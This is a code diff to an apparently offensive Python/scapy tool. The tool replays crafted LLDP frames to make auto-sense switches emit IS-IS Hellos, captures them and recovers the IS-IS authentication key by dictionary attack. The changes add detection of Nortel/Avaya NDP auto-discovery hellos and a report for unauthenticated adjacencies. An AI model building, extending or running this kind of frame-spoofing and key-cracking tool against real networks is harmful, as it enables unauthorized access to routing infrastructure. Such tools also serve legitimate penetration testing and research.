@@ -99,6 +99,13 @@ def derive_ip(input: bytes) -> bytes:
 def derive_autosense(input: bytes) -> bytes:
     return input[:3] + os.urandom(6) + input[-10:]
 
+# Nortel/Avaya NDP auto-discovery multicast (Segment Hello 01:00:81:00:01:00 and
+# FlatNet Hello 01:00:81:00:01:01). When auto-sense runs without authentication,
+# the switch keeps emitting these NDP hellos and never sends an IS-IS Hello.
+NDP_AUTOSENSE_PREFIX = "01:00:81:00:01"
+def is_ndp_autosense(packet: Packet) -> bool:
+    return packet.dst.lower().startswith(NDP_AUTOSENSE_PREFIX)
+
 # Derive received LLDP packet and send it back.
 # The crafted frame is sent repeatedly (~1s apart, up to `count` times) to keep
 # the target emitting ISIS Hellos, but stops immediately once stop_event is set
@@ -315,6 +322,11 @@ def main():
             log("Received ISIS Hello packet.")
             state["isis"] = pkt
             stop_sending.set()  # stop sending LLDP immediately
+        # Auto-sense NDP hello: seen when auto-sense runs without authentication.
+        # Just record it so we can report a meaningful result if no ISIS arrives.
+        elif is_ndp_autosense(pkt) and not state.get("ndp_seen"):
+            log("Received auto-sense NDP hello (no IS-IS authentication in use).")
+            state["ndp_seen"] = True
 
     LISTEN_TIMEOUT = 30  # seconds; Maximum LLDP timer
 
@@ -335,11 +347,12 @@ def main():
     countdown_thread = threading.Thread(target=countdown, daemon=True)
     countdown_thread.start()
 
-    # keep only LLDP and ISIS; ignore our own frame; stop as soon as ISIS is caught.
+    # keep LLDP, ISIS and auto-sense NDP hellos; ignore our own frame; stop as
+    # soon as ISIS is caught.
     sniff(
         iface=iface,
         lfilter=lambda p: p.src != i_mac
-            and (p.haslayer(LLDPDU) or p.haslayer(ISIS_CommonHdr)),
+            and (p.haslayer(LLDPDU) or p.haslayer(ISIS_CommonHdr) or is_ndp_autosense(p)),
         prn=handle,
         stop_filter=lambda p: "isis" in state,
         timeout=LISTEN_TIMEOUT,  # timeout if no LLDP/ISIS Hello is received in time
@@ -354,7 +367,11 @@ def main():
         state["sender"].join()
 
     if "isis" not in state:
-        print("No ISIS Hello captured within timeout.")
+        if state.get("ndp_seen"):
+            print("Auto-sense is active but no IS-IS Hello was received: the "
+                  "adjacency uses no authentication (no key to recover).")
+        else:
+            print("No ISIS Hello captured within timeout.")
         return
 
     # Retrieving the key can take a while (large dictionaries), so show a live
